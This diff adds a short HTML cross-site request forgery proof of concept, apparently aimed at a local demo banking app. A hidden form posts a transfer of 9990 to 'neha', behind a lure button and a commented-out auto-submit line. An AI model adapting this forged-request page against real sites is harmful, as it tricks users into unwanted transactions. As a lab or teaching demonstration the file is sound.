@@ -1,0 +1,17 @@
+<!DOCTYPE html>
+<html>
+<head><title>CSRF PoC</title></head>
+<body>
+    <h1>Click this harmless-looking link</h1>
+    <form action="http://127.0.0.1:5000/transfer" method="POST" id="csrf-form">
+        <input type="hidden" name="to" value="neha">
+        <input type="hidden" name="amount" value="9990">
+        <input type="submit" value="Click me for a surprise!">
+    </form>
+    <!-- Auto-submit version -->
+    <script>
+        // Uncomment the line below to auto-submit on page load
+        // document.getElementById('csrf-form').submit();
+    </script>
+</body>
+</html>
